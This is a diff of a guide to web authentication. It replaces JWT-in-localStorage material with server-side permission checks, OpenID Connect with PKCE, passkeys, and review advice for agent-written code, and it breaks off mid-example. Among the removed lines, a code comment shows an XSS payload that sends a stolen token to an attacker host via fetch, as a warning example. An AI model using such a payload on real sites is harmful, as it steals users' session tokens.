@@ -2,1037 +2,423 @@
 title: Authentication
 layout: doc
 slug: authentication
+reviewed: 2026-12-24
 ---
 
 # Authentication
 
-> - Verifies user identity before granting access
-> - Token-based systems (JWT) for SPAs
-> - Balances security between XSS and CSRF protection
+> - Authentication proves who is asking, authorisation decides what they may do
+> - Hiding a button is a courtesy. The endpoint behind it makes the decision
+> - Let a library or a provider do the proving, and read the permission rules yourself
 
 ## Key Insight
 
-**Authentication in SPAs uses token-based systems (JWT) stored in memory or httpOnly cookies**, where login returns an access token (short-lived, 15 min) and refresh token (long-lived, 7 days). The access token, included in the Authorization header (`Bearer eyJ...`), proves identity for API requests; the refresh token exchanges for a new access token when the access token expires; and logout clears all tokens, preventing further API access. **The critical security trade-off**: localStorage is vulnerable to XSS attacks (JavaScript can steal tokens), httpOnly cookies prevent XSS but require CSRF protection, and memory storage (React state) is most secure but lost on page refresh unless combined with refresh token flow.
+Authentication proves who is making a request; authorisation decides what that person may do, and both answers belong to the server. The browser collects the proof and shows the result. Everything it holds, including a hidden button, a route guard and a decoded token, can be changed by the person using it.
+
+That split matters when an agent writes the code. A sign-in form and a guarded page look finished in a demo, while the endpoint behind them still does whatever any caller asks. You only see the gap when you ask as a different user.
 
 ## Detailed Description
 
-Authentication is the process of **verifying user identity** before granting access to protected resources. In modern Single Page Applications, this involves maintaining user session state across multiple API calls without requiring re-login on every request.
+### Two questions, in order
 
-**Traditional Session-based Auth (Server-side Sessions):**
-- Server creates session after login, stores in database/Redis with session ID
-- Session ID sent to client as cookie
-- Every request includes cookie, server looks up session to verify user
-- **Problems for SPAs**: Doesn't scale horizontally (session stored on one server), CORS complications, not ideal for microservices
+Every protected request answers two questions. Who is asking? May they do this, to this record? The status code tells the interface which of them failed:
 
-**Token-based Authentication (Modern SPAs):**
-- Server creates JWT (JSON Web Token) after login containing user info + expiration
-- JWT sent to client, client stores token (memory, localStorage, cookie)
-- Every API request includes JWT in Authorization header: `Authorization: Bearer <token>`
-- Server verifies JWT signature without database lookup (stateless)
-- **Benefits**: Stateless (no server-side session storage), works with CORS, scales horizontally, microservice-friendly
+| Status | What it means | What the interface does |
+| --- | --- | --- |
+| `401` | We do not know who you are | Renew the [session](session.html) once, then offer sign-in |
+| `403` | We know you, and the answer is no | Explain. Do not send them to sign in |
+| `404` | Not found, or not yours to know about | Show "not found" |
 
-**JWT Structure (3 parts separated by dots):**
+The last row is deliberate. [HTTP lets a server answer `404`](https://www.rfc-editor.org/rfc/rfc9110.html#name-403-forbidden) when it wants to hide that a forbidden record exists. Use it for private records, where a `403` would confirm the guess.
 
-1. **Header**: Algorithm + token type → `{"alg": "HS256", "typ": "JWT"}`
-2. **Payload**: User data + expiration → `{"userId": 123, "role": "admin", "exp": 1672531200}`
-3. **Signature**: Prevents tampering → `HMACSHA256(header + payload, secret)`
+The second question has a trap of its own. A role such as `admin` holds for the whole application, but ownership holds for one record. A check that never looks at the record cannot tell your invoice from mine.
 
-**Core Auth Concepts:**
+### Where each answer is enforced
 
-1. **Login Flow**: Submit credentials → Server validates → Return access token + refresh token → Store tokens → Redirect to dashboard
-2. **Protected Routes**: Check if user is authenticated before rendering route, redirect to /login if not
-3. **Token Refresh**: Access token expires (15min) → Use refresh token to get new access token → Continue without re-login
-4. **Logout**: Clear tokens from storage → Optionally blacklist refresh token server-side → Redirect to /login
-5. **Role-Based Access Control (RBAC)**: JWT payload includes user roles → Check roles before showing UI/making API calls
+- **Database and endpoint.** This is the decision. Check as close to the data as you can, because every route to the data then passes the check.
+- **`proxy.js` in Next.js, or any layer in front.** A quick redirect for people who are plainly signed out. It cannot see the record, and a path left out of its matcher is not covered at all.
+- **[Router](router.html) guard.** Spares a signed-out user a page of errors.
+- **[Container](container.html).** Reads the server's answer and passes a plain prop down. Components under `src/ui` never learn what a role is.
 
-**Token Storage Options (Security Trade-offs):**
+Only the first one is security. The other three make the application pleasant, and each may be wrong without anybody losing data.
 
-| Storage | XSS Vulnerable? | CSRF Vulnerable? | Persists Refresh? | Best For |
-|---------|-----------------|------------------|-------------------|----------|
-| **localStorage** | ✅ Yes (JS can read) | ❌ No | ✅ Yes | Prototypes (not production) |
-| **sessionStorage** | ✅ Yes (JS can read) | ❌ No | ❌ No (clears on tab close) | Testing |
-| **Memory (React state)** | ❌ No | ❌ No | ❌ No (lost on refresh) | Most secure + refresh token |
-| **httpOnly cookie** | ❌ No (JS can't read) | ✅ Yes (needs CSRF token) | ✅ Yes | Production (with CSRF protection) |
+So send the interface the answer, not the rule. An endpoint that returns `can: { delete: false }` next to the project leaves no `user.role === "admin"` to copy from component to component.
 
-**Refresh Token Pattern:**
-- Access token: Short-lived (15 minutes), included in every API request, stored in memory
-- Refresh token: Long-lived (7 days), httpOnly cookie, used only to get new access token
-- When access token expires: Call `/auth/refresh` with refresh token → Get new access token → Continue
-- Why? Limits damage if access token stolen (expires quickly), refresh token in httpOnly cookie can't be stolen by JavaScript
+### Choosing the proof
 
-**Common Auth Patterns:**
+| Proof | Fits when | What you take on |
+| --- | --- | --- |
+| Provider (OpenID Connect) | Users have a work or social account | Redirect, callback, linking accounts |
+| Passkey | You want no password to steal or phish | Recovery after a lost device |
+| Email link | People sign in rarely | Their mailbox becomes the key |
+| Password | Nothing above fits | Hashing, reset, rate limits, blocklists |
 
-1. **Protected Route Component**: Wrapper that checks authentication before rendering child routes
-2. **useAuth Hook**: Provides login, logout, user info, isAuthenticated state
-3. **Axios Interceptors**: Automatically add Authorization header to requests, handle 401 errors, refresh tokens
-4. **Auth Context**: React Context providing authentication state and actions globally
+A passkey is a key pair. The private key stays with the user's device or password manager, and the browser offers it only to the site it was made for. That is why a lookalike domain gets nothing.
 
-**Why Authentication Matters:**
-- **Security**: Prevent unauthorized access to user data and admin features
-- **Personalization**: Show user-specific content, settings, saved preferences
-- **Authorization**: Different permissions for users vs admins vs guests
-- **Compliance**: GDPR, HIPAA require user identity verification for data access
-- **Business Logic**: Subscriptions, payments, user history all require authentication
+If you do keep passwords, check which rules your sign-up form enforces. "Eight characters, one capital, one number, one symbol" is what a generated sign-up form tends to ask for. NIST's current guideline says the opposite: no composition rules, at least 15 characters when the password is the only factor, and a check against known weak or leaked passwords.
+
+### You may not need a token in the browser
+
+Access tokens were made for calling somebody else's API. When your frontend and your backend share a domain, the backend can run the sign-in and then set a session cookie. The IETF's guidance for browser applications, published in August 2026, says OAuth between such a pair is often not needed.
+
+When you do call other APIs, the same guidance puts the backend-for-frontend first: the server keeps the tokens and forwards the calls. Cookie flags, expiry and renewal belong to [Session](session.html).
+
+### What an agent gets wrong here
+
+Ask for "admins can delete projects" and you get a prop, a condition around the button and perhaps a guarded route. All of it is visible, so all of it gets written. The missing check is on a server that the agent was not shown, and nothing on the screen says it is missing.
+
+In the Elegant templates the gap is wider, because there is no server. `src/utils/api.js`, where a template has one, imitates it with `localStorage` inside the browser. An agent told to "add login" has nowhere else to compare a password, so it does it there. The demo works, the test passes, and nothing is protected.
+
+### Lines a person must read
+
+An agent can draft most of this. Do not merge these parts on a green test run:
+
+- **Permission rules** and database policies. Only you know who should be allowed.
+- **Verification settings:** algorithm, issuer, audience, origin, challenge.
+- **Every redirect target**, both the registered callback and `returnTo`.
+- **Account recovery and linking.** The weakest way in sets the strength of the account.
+
+And some code should not be written at all, by anyone on your team: password hashing, token signing, and the OAuth exchange. Libraries have done them, and been attacked, for years.
 
 ## Code Examples
 
-### Basic Example: Login Flow with JWT
+### Basic Example: Two questions, one endpoint
 
-{% raw %}
-```javascript
-// ===== AUTH CONTEXT + LOGIN =====
-// AuthContext.js - Global authentication state
+A Next.js 16 route handler. The shape is the same in any framework: `401`, find the record, ask about that record, act.
 
-import React, { createContext, useContext, useState, useEffect } from 'react';
+```js
+// app/api/projects/[id]/route.js
+import { currentUser } from "@/server/session";
+import { can } from "@/server/permissions";
+import { projects } from "@/server/db";
 
-const AuthContext = createContext(null);
+export async function DELETE(request, { params }) {
+  const user = await currentUser(); // who is asking? (from the session cookie)
+  if (!user) return new Response(null, { status: 401 });
 
-export function AuthProvider({ children }) {
-  const [user, setUser] = useState(null);
-  const [token, setToken] = useState(null);
-  const [loading, setLoading] = useState(true);
-  
-  // Check if user is already logged in on mount
-  useEffect(() => {
-    const storedToken = localStorage.getItem('token');
-    if (storedToken) {
-      // Validate token and get user info
-      validateToken(storedToken);
-    } else {
-      setLoading(false);
-    }
-  }, []);
-  
-  const validateToken = async (token) => {
-    try {
-      const response = await fetch('/api/auth/me', {
-        headers: {
-          'Authorization': `Bearer ${token}`
-        }
-      });
-      
-      if (response.ok) {
-        const userData = await response.json();
-        setUser(userData);
-        setToken(token);
-      } else {
-        // Token invalid, clear it
-        localStorage.removeItem('token');
-      }
-    } catch (error) {
-      console.error('Token validation failed:', error);
-    } finally {
-      setLoading(false);
-    }
-  };
-  
-  const login = async (email, password) => {
-    try {
-      const response = await fetch('/api/auth/login', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ email, password })
-      });
-      
-      if (!response.ok) {
-        throw new Error('Login failed');
-      }
-      
-      const data = await response.json();
-      const { access_token, user: userData } = data;
-      
-      // Store token
-      localStorage.setItem('token', access_token);
-      setToken(access_token);
-      setUser(userData);
-      
-      return { success: true };
-    } catch (error) {
-      return { success: false, error: error.message };
-    }
-  };
-  
-  const logout = () => {
-    localStorage.removeItem('token');
-    setToken(null);
-    setUser(null);
-  };
-  
-  const value = {
-    user,
-    token,
-    login,
-    logout,
-    isAuthenticated: !!user,
-    loading
-  };
-  
-  return (
-    <AuthContext.Provider value={value}>
-      {children}
-    </AuthContext.Provider>
-  );
-}
-
-export function useAuth() {
-  const context = useContext(AuthContext);
-  if (!context) {
-    throw new Error('useAuth must be used within AuthProvider');
+  const { id } = await params;
+  const project = await projects.find(id);
+  if (!project || !can(user, "read", project)) { // do not say that it exists
+    return new Response(null, { status: 404 });
   }
-  return context;
+  if (!can(user, "delete", project)) return new Response(null, { status: 403 }); // may they?
+
+  await projects.remove(id);
+  return new Response(null, { status: 204 });
 }
-
-
-// ===== LOGIN FORM COMPONENT =====
-// LoginPage.js - Login form using useAuth hook
-
-import React, { useState } from 'react';
-import { useNavigate } from 'react-router-dom';
-import { useAuth } from './AuthContext';
-
-function LoginPage() {
-  const [email, setEmail] = useState('');
-  const [password, setPassword] = useState('');
-  const [error, setError] = useState('');
-  const [isSubmitting, setIsSubmitting] = useState(false);
-  
-  const { login } = useAuth();
-  const navigate = useNavigate();
-  
-  const handleSubmit = async (e) => {
-    e.preventDefault();
-    setError('');
-    setIsSubmitting(true);
-    
-    const result = await login(email, password);
-    
-    if (result.success) {
-      navigate('/dashboard');
-    } else {
-      setError(result.error || 'Invalid email or password');
-    }
-    
-    setIsSubmitting(false);
-  };
-  
-  return (
-    <div className="login-page">
-      <h1>Login</h1>
-      
-      {error && (
-        <div className="error-message" role="alert">
-          {error}
-        </div>
-      )}
-      
-      <form onSubmit={handleSubmit}>
-        <div className="form-group">
-          <label htmlFor="email">Email</label>
-          <input
-            id="email"
-            type="email"
-            value={email}
-            onChange={(e) => setEmail(e.target.value)}
-            required
-          />
-        </div>
-        
-        <div className="form-group">
-          <label htmlFor="password">Password</label>
-          <input
-            id="password"
-            type="password"
-            value={password}
-            onChange={(e) => setPassword(e.target.value)}
-            required
-          />
-        </div>
-        
-        <button type="submit" disabled={isSubmitting}>
-          {isSubmitting ? 'Logging in...' : 'Login'}
-        </button>
-      </form>
-    </div>
-  );
-}
-
-export default LoginPage;
-
-
-// ===== PROTECTED ROUTE =====
-// ProtectedRoute.js - Redirect to login if not authenticated
-
-import { Navigate, useLocation } from 'react-router-dom';
-import { useAuth } from './AuthContext';
-
-function ProtectedRoute({ children }) {
-  const { isAuthenticated, loading } = useAuth();
-  const location = useLocation();
-  
-  if (loading) {
-    return <div>Loading...</div>;
-  }
-  
-  if (!isAuthenticated) {
-    // Redirect to login, save attempted URL
-    return <Navigate to="/login" state={{ from: location.pathname }} replace />;
-  }
-  
-  return children;
-}
-
-export default ProtectedRoute;
-
-
-// ===== APP ROUTING =====
-// App.js - Setup routes with protection
-
-import { BrowserRouter, Routes, Route } from 'react-router-dom';
-import { AuthProvider } from './AuthContext';
-import LoginPage from './LoginPage';
-import Dashboard from './Dashboard';
-import ProtectedRoute from './ProtectedRoute';
-
-function App() {
-  return (
-    <AuthProvider>
-      <BrowserRouter>
-        <Routes>
-          <Route path="/login" element={<LoginPage />} />
-          
-          <Route
-            path="/dashboard"
-            element={
-              <ProtectedRoute>
-                <Dashboard />
-              </ProtectedRoute>
-            }
-          />
-          
-          <Route path="/" element={<Navigate to="/dashboard" />} />
-        </Routes>
-      </BrowserRouter>
-    </AuthProvider>
-  );
-}
-
-export default App;
 ```
-{% endraw %}
 
-### Practical Example: Axios Interceptors with Token Refresh
-
-```javascript
-// ===== AXIOS INSTANCE WITH INTERCEPTORS =====
-// api.js - Automatic token handling
-
-import axios from 'axios';
-
-const api = axios.create({
-  baseURL: '/api',
-  headers: {
-    'Content-Type': 'application/json'
-  }
-});
-
-// Request interceptor - Add token to every request
-api.interceptors.request.use(
-  (config) => {
-    const token = localStorage.getItem('token');
-    if (token) {
-      config.headers.Authorization = `Bearer ${token}`;
-    }
-    return config;
-  },
-  (error) => {
-    return Promise.reject(error);
-  }
-);
-
-// Response interceptor - Handle 401 errors and refresh token
-let isRefreshing = false;
-let failedQueue = [];
-
-const processQueue = (error, token = null) => {
-  failedQueue.forEach(prom => {
-    if (error) {
-      prom.reject(error);
-    } else {
-      prom.resolve(token);
-    }
-  });
-  
-  failedQueue = [];
+```js
+// server/permissions.js: the only file that knows the rules
+const isAdmin = (user) => user.role === "admin";
+const rules = {
+  read: (user, project) => project.memberIds.includes(user.id) || isAdmin(user),
+  delete: (user, project) => project.ownerId === user.id || isAdmin(user),
 };
 
-api.interceptors.response.use(
-  (response) => response,
-  async (error) => {
-    const originalRequest = error.config;
-    
-    // If 401 and we haven't tried to refresh yet
-    if (error.response?.status === 401 && !originalRequest._retry) {
-      if (isRefreshing) {
-        // Already refreshing, queue this request
-        return new Promise((resolve, reject) => {
-          failedQueue.push({ resolve, reject });
-        })
-          .then(token => {
-            originalRequest.headers.Authorization = `Bearer ${token}`;
-            return api(originalRequest);
-          })
-          .catch(err => Promise.reject(err));
-      }
-      
-      originalRequest._retry = true;
-      isRefreshing = true;
-      
-      try {
-        // Call refresh endpoint
-        const response = await axios.post('/api/auth/refresh', {
-          refresh_token: localStorage.getItem('refresh_token')
-        });
-        
-        const { access_token } = response.data;
-        localStorage.setItem('token', access_token);
-        
-        // Update default header
-        api.defaults.headers.Authorization = `Bearer ${access_token}`;
-        originalRequest.headers.Authorization = `Bearer ${access_token}`;
-        
-        processQueue(null, access_token);
-        
-        return api(originalRequest);
-      } catch (refreshError) {
-        processQueue(refreshError, null);
-        
-        // Refresh failed, logout user
-        localStorage.removeItem('token');
-        localStorage.removeItem('refresh_token');
-        window.location.href = '/login';
-        
-        return Promise.reject(refreshError);
-      } finally {
-        isRefreshing = false;
-      }
-    }
-    
-    return Promise.reject(error);
-  }
+export function can(user, action, project) {
+  // an action nobody wrote a rule for is refused
+  return Object.hasOwn(rules, action) && rules[action](user, project);
+}
+```
+
+`user` comes from the session and `project` from the database. Neither comes from the request body, where the caller could write anything.
+
+If the browser talks to the database directly, the rule moves into the database. These lines are from the migration behind this site's own progress table, in its repository:
+
+```sql
+-- supabase/migrations/0001_progress.sql
+alter table public.progress enable row level security;
+
+create policy "progress: owner can read" on public.progress
+  for select to authenticated
+  using ((select auth.uid()) = user_id);
+
+create policy "progress: owner can insert" on public.progress
+  for insert to authenticated
+  with check ((select auth.uid()) = user_id);
+```
+
+The key that this site ships to every browser is public, so policies like these are all that separates one learner's rows from another's.
+
+### Practical Example: Sign-in with a provider
+
+OpenID Connect sends the user away and gets them back with a one-time code. PKCE ties that code to the visit that asked for it, so a stolen code is useless on its own. This runs on the server, with `openid-client` 6:
+
+```js
+// server/sign-in.js
+import * as client from "openid-client";
+import { users } from "./db";
+
+const config = await client.discovery(
+  new URL(process.env.OIDC_ISSUER),
+  process.env.OIDC_CLIENT_ID,
+  process.env.OIDC_CLIENT_SECRET,
 );
 
-export default api;
+export async function startSignIn(session) {
+  // new values for every attempt, kept on the server
+  session.codeVerifier = client.randomPKCECodeVerifier();
+  session.nonce = client.randomNonce();
 
-
-// ===== USING THE API INSTANCE =====
-// UserProfile.js - Fetch protected data
-
-import React, { useEffect, useState } from 'react';
-import api from './api';
-
-function UserProfile() {
-  const [profile, setProfile] = useState(null);
-  const [loading, setLoading] = useState(true);
-  
-  useEffect(() => {
-    fetchProfile();
-  }, []);
-  
-  const fetchProfile = async () => {
-    try {
-      // Token automatically added by interceptor
-      const response = await api.get('/users/me');
-      setProfile(response.data);
-    } catch (error) {
-      console.error('Failed to fetch profile:', error);
-    } finally {
-      setLoading(false);
-    }
-  };
-  
-  const updateProfile = async (updates) => {
-    try {
-      const response = await api.patch('/users/me', updates);
-      setProfile(response.data);
-    } catch (error) {
-      console.error('Failed to update profile:', error);
-    }
-  };
-  
-  if (loading) return <div>Loading profile...</div>;
-  if (!profile) return <div>No profile found</div>;
-  
-  return (
-    <div>
-      <h1>{profile.name}</h1>
-      <p>Email: {profile.email}</p>
-      <p>Role: {profile.role}</p>
-    </div>
-  );
+  return client.buildAuthorizationUrl(config, {
+    redirect_uri: "https://app.example.com/callback",
+    scope: "openid email",
+    code_challenge: await client.calculatePKCECodeChallenge(session.codeVerifier),
+    code_challenge_method: "S256",
+    nonce: session.nonce,
+  });
 }
 
-export default UserProfile;
-```
-
-### Advanced Example: Secure Token Storage with Refresh Flow
-
-```javascript
-// ===== SECURE AUTH SERVICE =====
-// authService.js - Memory storage + httpOnly cookies for refresh token
-
-class AuthService {
-  constructor() {
-    this.accessToken = null;  // Stored in memory only
-    this.tokenExpirationTime = null;
-    this.refreshTokenTimer = null;
-  }
-  
-  async login(email, password) {
-    try {
-      const response = await fetch('/api/auth/login', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ email, password }),
-        credentials: 'include'  // Include cookies (refresh token)
-      });
-      
-      if (!response.ok) {
-        throw new Error('Login failed');
-      }
-      
-      const data = await response.json();
-      
-      // Access token in memory
-      this.accessToken = data.access_token;
-      this.tokenExpirationTime = Date.now() + (data.expires_in * 1000);
-      
-      // Refresh token sent as httpOnly cookie by server
-      // JavaScript cannot access it (XSS protection)
-      
-      // Schedule automatic refresh before expiration
-      this.scheduleTokenRefresh();
-      
-      return { success: true, user: data.user };
-    } catch (error) {
-      return { success: false, error: error.message };
-    }
-  }
-  
-  scheduleTokenRefresh() {
-    // Clear existing timer
-    if (this.refreshTokenTimer) {
-      clearTimeout(this.refreshTokenTimer);
-    }
-    
-    // Refresh 1 minute before expiration
-    const refreshTime = this.tokenExpirationTime - Date.now() - 60000;
-    
-    if (refreshTime > 0) {
-      this.refreshTokenTimer = setTimeout(() => {
-        this.refreshToken();
-      }, refreshTime);
-    }
-  }
-  
-  async refreshToken() {
-    try {
-      const response = await fetch('/api/auth/refresh', {
-        method: 'POST',
-        credentials: 'include'  // Send httpOnly cookie with refresh token
-      });
-      
-      if (!response.ok) {
-        throw new Error('Token refresh failed');
-      }
-      
-      const data = await response.json();
-      
-      // Update access token
-      this.accessToken = data.access_token;
-      this.tokenExpirationTime = Date.now() + (data.expires_in * 1000);
-      
-      // Schedule next refresh
-      this.scheduleTokenRefresh();
-      
-      return true;
-    } catch (error) {
-      // Refresh failed, logout user
-      this.logout();
-      window.location.href = '/login';
-      return false;
-    }
-  }
-  
-  async logout() {
-    try {
-      // Call logout endpoint to invalidate refresh token
-      await fetch('/api/auth/logout', {
-        method: 'POST',
-        credentials: 'include'
-      });
-    } catch (error) {
-      console.error('Logout error:', error);
-    } finally {
-      // Clear access token from memory
-      this.accessToken = null;
-      this.tokenExpirationTime = null;
-      
-      if (this.refreshTokenTimer) {
-        clearTimeout(this.refreshTokenTimer);
-        this.refreshTokenTimer = null;
-      }
-    }
-  }
-  
-  getAccessToken() {
-    // Check if token is still valid
-    if (this.accessToken && Date.now() < this.tokenExpirationTime) {
-      return this.accessToken;
-    }
-    return null;
-  }
-  
-  isAuthenticated() {
-    return this.getAccessToken() !== null;
-  }
-}
-
-export default new AuthService();
-
-
-// ===== ROLE-BASED ACCESS CONTROL =====
-// RoleGuard.js - Check user roles for access
-
-import { useAuth } from './AuthContext';
-import { Navigate } from 'react-router-dom';
-
-function RoleGuard({ children, requiredRole }) {
-  const { user, isAuthenticated, loading } = useAuth();
-  
-  if (loading) {
-    return <div>Loading...</div>;
-  }
-  
-  if (!isAuthenticated) {
-    return <Navigate to="/login" replace />;
-  }
-  
-  // Check if user has required role
-  if (requiredRole && user.role !== requiredRole) {
-    return <Navigate to="/unauthorized" replace />;
-  }
-  
-  return children;
-}
-
-export default RoleGuard;
-
-
-// ===== USAGE IN ROUTES =====
-// AdminPanel.js - Only accessible to admins
-
-import RoleGuard from './RoleGuard';
-
-function App() {
-  return (
-    <Routes>
-      <Route path="/login" element={<LoginPage />} />
-      
-      <Route
-        path="/admin"
-        element={
-          <RoleGuard requiredRole="admin">
-            <AdminPanel />
-          </RoleGuard>
-        }
-      />
-      
-      <Route
-        path="/dashboard"
-        element={
-          <ProtectedRoute>
-            <Dashboard />
-          </ProtectedRoute>
-        }
-      />
-    </Routes>
-  );
-}
-
-
-// ===== DECODE JWT TO GET USER INFO =====
-// jwtUtils.js - Parse JWT payload
-
-export function decodeJWT(token) {
-  try {
-    const parts = token.split('.');
-    if (parts.length !== 3) {
-      throw new Error('Invalid JWT');
-    }
-    
-    // Decode base64 payload
-    const payload = JSON.parse(atob(parts[1]));
-    return payload;
-  } catch (error) {
-    console.error('Failed to decode JWT:', error);
-    return null;
-  }
-}
-
-export function isTokenExpired(token) {
-  const payload = decodeJWT(token);
-  if (!payload || !payload.exp) {
-    return true;
-  }
-  
-  // exp is in seconds, Date.now() is in milliseconds
-  return Date.now() >= payload.exp * 1000;
-}
-
-// Usage
-const token = localStorage.getItem('token');
-if (token && !isTokenExpired(token)) {
-  const payload = decodeJWT(token);
-  console.log('User ID:', payload.userId);
-  console.log('Roles:', payload.roles);
+export async function finishSignIn(callbackUrl, session) {
+  const tokens = await client.authorizationCodeGrant(config, callbackUrl, {
+    pkceCodeVerifier: session.codeVerifier,
+    expectedNonce: session.nonce,
+  });
+  const { iss, sub } = tokens.claims();
+  return users.findOrCreate({ iss, sub });
 }
 ```
+
+Two lines deserve your attention in review. The account is keyed on `iss` and `sub`, because the specification promises that only this pair is unique and stable. An email address can change hands. And the secret is read on the server. Vite copies any variable whose name starts with `VITE_` into the bundle when the frontend reads it, so a secret must never get that prefix.
+
+Once the user is known, issue a new session id. One that was planted before sign-in is then worthless.
+
+### Advanced Example: Sign-in with a passkey
+
+The browser asks the device to sign a challenge. It cannot judge the result, so it passes it on.
+
+```js
+// passkey.js, in the browser
+export async function signInWithPasskey() {
+  const options = await fetch("/passkey/options", { method: "POST" });
+  const credential = await navigator.credentials.get({
+    publicKey: PublicKeyCredential.parseRequestOptionsFromJSON(await options.json()),
+  });
+  const result = await fetch("/passkey/verify", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(credential),
+  });
+  return result.ok;
+}
+```
+
+```js
+// server/passkey.js, with @simplewebauthn/server 14
+import { verifyAuthenticationResponse } from "@simplewebauthn/server";
+import { passkeys } from "./db";
+
+export async function userFromPasskey(response, session) {
+  const expectedChallenge = session.challenge;
+  delete session.challenge; // one challenge, one attempt
+
+  const passkey = await passkeys.find(response.id);
+  if (!passkey || !expectedChallenge) return null;
+
+  // throws on a wrong origin or challenge, and a bad signature gives verified: false
+  const { verified, authenticationInfo } = await verifyAuthenticationResponse({
+    response,
+    expectedChallenge,
+    expectedOrigin: "https://app.example.com",
+    expectedRPID: "app.example.com",
+    credential: passkey,
+  });
+  if (!verified) return null;
+
+  await passkeys.update(passkey.id, { counter: authenticationInfo.newCounter });
+  return passkey.userId;
+}
+```
+
+Look at where the three `expected` values come from. If generated code takes any of them from the request, the check compares the caller's claim with itself.
+
+## Context Engineering
+
+Most tasks need the agent to see a pattern. This one needs it to see an absence: which side the server is on, and what happens when nobody checks. A repository shows neither, so you have to say it.
+
+### What the agent needs to see
+
+| Context | Why it earns its place |
+| --- | --- |
+| `src/utils/api.js` | Every request leaves here. Say that it is a mock, so no check inside it counts |
+| `server/permissions.js`, or a table of who may do what | A product decision that no code can reveal |
+| The provider's `/.well-known/openid-configuration` | The real issuer, endpoints and PKCE support, with nothing to guess |
+| The auth library and version in `package.json` | `openid-client` 6 was a complete rewrite, so examples for 5 do not run |
+| [`server-authentication`](/skills/server-authentication/SKILL.md) skill | The order of the checks, and the list of code not to write |
+
+**Leave out** anything that still works as a key: `.env`, a client secret, a real token, or a request saved with "Copy as cURL", which carries your cookies, so whoever reads it is signed in as you. Describe the shape of the token instead, or replace the values first.
+
+### A rule worth writing down
+
+```markdown
+## Authentication and permissions
+- Every handler, loader and server action calls currentUser() first, or has a `// public:` comment that says why not.
+- Then it calls can(user, action, record). Never take a user id or a role from the request.
+- Rules live in server/permissions.js. Components read record.can, never user.role.
+- Signed out: 401. Refused: 403, or 404 when the record itself is private.
+- Verify tokens with the library: signature, algorithm, issuer, audience, expiry.
+- Do not write password hashing, token signing or an OAuth exchange.
+- No secret in a variable that starts with VITE_ or NEXT_PUBLIC_.
+- Name every change to a rule, a policy or a redirect in the pull request.
+```
+
+### How to check the result
+
+- **What is new.** Run this before and after the change. In `chota-react-saga` it prints nothing today, because the template has no sign-in. Every line it prints afterwards is one to read, and a `.role` under `src/ui` is a rule in the wrong place.
+
+  ```bash
+  grep -rniE "password|jwt|bearer|atob\(|isadmin|\.role\b|client_secret" src
+  ```
+
+- **Three callers.** Call each protected endpoint with no session, as another user, and as the owner. The handler in the basic example answers `401`, `404` and `204`, in that order. Ask for this as a test per endpoint, and look for the middle one. A suite written from the screen has no second user.
+- **A forged token.** Change one character in the middle of a token and send it. Anything but `401` means that the server decodes and does not verify.
+- **The redirect.** In the DevTools Network panel, the request to the provider has `response_type=code` and `code_challenge_method=S256`. The URL that comes back has a `code` and never an `access_token`.
 
 ## Common Mistakes
 
-### 1. Storing JWT in localStorage (XSS Vulnerability)
-**Mistake:** Storing authentication tokens in localStorage where malicious JavaScript can steal them.
+### 1. A rule in the component, a session check on the server
+**Mistake:** The button knows who may delete. The endpoint only knows that somebody is signed in.
 
-```javascript
-// ❌ BAD: localStorage vulnerable to XSS attacks
-function login(email, password) {
-  fetch('/api/login', {
-    method: 'POST',
-    body: JSON.stringify({ email, password })
-  })
-    .then(r => r.json())
-    .then(data => {
-      localStorage.setItem('token', data.access_token);
-      // If attacker injects <script> tag via XSS:
-      // <script>
-      //   fetch('https://evil.com/steal?token=' + localStorage.getItem('token'))
-      // </script>
-      // Now attacker has your token!
-    });
-}
+```jsx
+// ❌ BAD: any signed-in user can send this request without the button
+{user.role === "admin" && <Button onClick={() => removeProject(id)}>Delete</Button>}
 
-
-// ✅ GOOD: Store in memory + httpOnly cookie for refresh token
-class AuthService {
-  constructor() {
-    this.accessToken = null;  // Memory only, XSS can't access
-  }
-  
-  async login(email, password) {
-    const response = await fetch('/api/login', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ email, password }),
-      credentials: 'include'  // Server sets httpOnly cookie
-    });
-    
-    const data = await response.json();
-    
-    // Access token in memory (lost on refresh, but short-lived)
-    this.accessToken = data.access_token;
-    
-    // Refresh token sent as httpOnly cookie
-    // JavaScript CANNOT access it: document.cookie won't show it
-    // XSS attacks can't steal it
-  }
-  
-  getToken() {
-    return this.accessToken;
-  }
-}
-
-// Server-side (Node.js/Express):
-app.post('/api/login', (req, res) => {
-  // ... validate credentials ...
-  
-  const accessToken = generateAccessToken(user);  // 15 min expiry
-  const refreshToken = generateRefreshToken(user);  // 7 days expiry
-  
-  // Send refresh token as httpOnly cookie
-  res.cookie('refreshToken', refreshToken, {
-    httpOnly: true,  // JavaScript can't access
-    secure: true,    // HTTPS only
-    sameSite: 'strict',  // CSRF protection
-    maxAge: 7 * 24 * 60 * 60 * 1000  // 7 days
-  });
-  
-  res.json({
-    access_token: accessToken,
-    expires_in: 900  // 15 minutes
-  });
-});
-```
-
-**Why it matters:** XSS attacks can steal localStorage tokens, gaining full account access. httpOnly cookies can't be accessed by JavaScript.
-
-### 2. Not Handling Token Expiration
-**Mistake:** Continuing to use expired tokens, causing 401 errors on every request.
-
-```javascript
-// ❌ BAD: No expiration handling
-function fetchUserData() {
-  const token = localStorage.getItem('token');
-  
-  fetch('/api/users/me', {
-    headers: {
-      'Authorization': `Bearer ${token}`
-    }
-  })
-    .then(r => {
-      if (r.status === 401) {
-        // Token expired! But user just sees "Unauthorized"
-        // No automatic refresh, user must login again
-        alert('Please login again');
-      }
-      return r.json();
-    });
-}
-
-
-// ✅ GOOD: Automatic token refresh on 401
-let isRefreshing = false;
-let refreshSubscribers = [];
-
-api.interceptors.response.use(
-  response => response,
-  async error => {
-    const originalRequest = error.config;
-    
-    if (error.response?.status === 401 && !originalRequest._retry) {
-      if (isRefreshing) {
-        // Already refreshing, wait for it
-        return new Promise(resolve => {
-          refreshSubscribers.push((token) => {
-            originalRequest.headers.Authorization = `Bearer ${token}`;
-            resolve(api(originalRequest));
-          });
-        });
-      }
-      
-      originalRequest._retry = true;
-      isRefreshing = true;
-      
-      try {
-        const { data } = await axios.post('/api/auth/refresh', {}, {
-          withCredentials: true  // Send httpOnly cookie
-        });
-        
-        const newToken = data.access_token;
-        authService.accessToken = newToken;
-        
-        // Retry all queued requests
